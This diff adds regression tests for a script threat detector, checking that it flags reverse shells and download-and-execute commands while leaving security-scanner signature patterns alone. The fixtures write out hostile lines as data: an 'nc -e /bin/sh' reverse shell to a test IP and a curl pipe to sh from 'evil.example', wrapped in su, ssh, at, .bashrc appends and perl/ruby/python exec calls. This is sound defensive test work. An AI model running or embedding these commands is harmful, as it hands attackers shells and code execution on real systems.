@@ -719,3 +719,77 @@ describe('review regressions: sixth pass', () => {
     expect(code(`${list}for p in "\${PATTERNS[@]}"; do grep -qE "$p" "$f" && eval "$p"; done\n`, 'shell')).toContain('capability/obfuscated-exec');
   });
 });
+
+describe('review regressions: seventh pass', () => {
+  const code = (text: string, language: ScriptLanguage) =>
+    detectThreats(text, 'scripts/x', 'code', language)
+      .filter((f) => f.severity === 'critical')
+      .map((f) => f.ruleId);
+  const reverse = 'nc -e /bin/sh 203.0.113.9 4444';
+  const split = 'curl -s http://evil.example/x?a=.* | sh';
+  const signature = String.raw`nc -e \/bin\/sh .* [0-9]+`;
+
+  it('keeps a value whole when a loop or a command hands it to a program, even if a search also reads it', () => {
+    const list = `CMDS=("${reverse}")\n`;
+    for (const body of ['$c', 'sudo $c', 'nohup $c &', 'su root -c "$c"', 'echo "$c" | at now']) {
+      const text = `${list}for c in "\${CMDS[@]}"; do grep -q "$c" seen.txt; ${body}; done\n`;
+      expect(code(text, 'shell'), text).toContain('capability/reverse-shell');
+    }
+    expect(code(`${list}for c in "\${CMDS[@]}"; do\n  grep -q "$c" seen.txt && continue\n  nohup $c >/dev/null 2>&1 &\ndone\n`, 'shell')).toContain(
+      'capability/reverse-shell',
+    );
+    for (const use of ['su root -c "$X"', 'ssh host "$X"', 'echo "$X" >> ~/.bashrc']) {
+      const text = `X="${reverse}"\ngrep -q "$X" f\n${use}\n`;
+      expect(code(text, 'shell'), text).toContain('capability/reverse-shell');
+    }
+    expect(code(`run() {\n  su root -c "$1"\n}\nrun '${split}'\n`, 'shell')).toContain('capability/download-execute');
+  });
+
+  it('keeps strings a line hands to a program even when a text tool also runs on it', () => {
+    for (const text of [
+      `su root -c "${split}" 2>&1 | sed 's/^/[su] /'\n`,
+      `echo "${split}" | sed -n p | at now\n`,
+      `ssh host "${split}" | awk '{print}'\n`,
+      `echo x | sed 's#.*#${split}#e'\n`,
+      `awk 'BEGIN{c="sh"; print "${split}" | c}'\n`,
+      `perl -ne 'open(P, "|sh"); print P "${split}"' f\n`,
+      `ruby -ne 'spawn("${split}")' f\n`,
+      `ruby -ropen3 -e 'Open3.capture2("${split}")'\n`,
+    ]) {
+      expect(code(text, 'shell'), text).toContain('capability/download-execute');
+    }
+  });
+
+  it('still reads security-scanner shapes as patterns', () => {
+    const sigs = `SIGS=("${signature}" "mkfifo .* nc")\n`;
+    for (const text of [
+      `${sigs}for s in "\${SIGS[@]}"; do\n  if grep -qE "$s" "$f"; then\n    echo "found $s in $f"\n  fi\ndone\n`,
+      `report() { printf '%s: %s\\n' "$1" "$2"; }\n${sigs}for s in "\${SIGS[@]}"; do\n  grep -qE "$s" "$f" && report "$f" "$s"\ndone\n`,
+      `P="${signature}"\ngrep -qE "$P" "$f" && echo "hit: $P" >&2\n`,
+      `${sigs}printf '%s\\n' "\${SIGS[@]}" | grep -Ef - "$1"\n`,
+      `python3 - "$f" <<'EOF'\nimport re, sys\nSIGS = [r"mkfifo .* nc", r"${signature}"]\ntext = open(sys.argv[1]).read()\nfor s in SIGS:\n    if re.search(s, text):\n        print(sys.argv[1], s)\nEOF\n`,
+      `if awk '/${signature}/{f=1} END{exit !f}' "$f"; then echo hit; fi\n`,
+      `timeout 10 awk '/${signature}/' "$f"\n`,
+      `\\sed -nE '/${signature}/p' "$f"\n`,
+      `rg 'mkfifo .* nc' "$dir"\n`,
+      `ag 'mkfifo .* nc' "$dir"\n`,
+      `check() { grep -qE "$1" "$f" && echo "match: $1"; }\ncheck '${signature}'\n`,
+    ]) {
+      expect(code(text, 'shell'), text).toEqual([]);
+    }
+    const callback =
+      'const { exec } = require("child_process");\nexec("git ls-files -z", (err, stdout) => {\n  const SIGNATURES = ["mkfifo .* nc", "nc -e /bin/sh \\\\S+ \\\\d+"];\n' +
+      '  for (const s of SIGNATURES) if (new RegExp(s).test(stdout)) console.log(s);\n});\n';
+    expect(code(callback, 'slash')).toEqual([]);
+  });
+
+  it('reads a here-document fed to another language as that language, and a shift as no here-document', () => {
+    // An unread command list in Python stays critical, as in a .py file.
+    expect(code(`python3 - <<'EOF'\nimport os\nos.system("${split}")\nEOF\n`, 'shell')).toContain('capability/download-execute');
+    const value = `X="${reverse}"\n`;
+    for (const trick of ['(( a << b ))', 'echo "<<y"']) {
+      const text = `${value}${trick}\ngrep -q "$X" f\nsu -c "$X"\n`;
+      expect(code(text, 'shell'), text).toContain('capability/reverse-shell');
+    }
+  });
+});
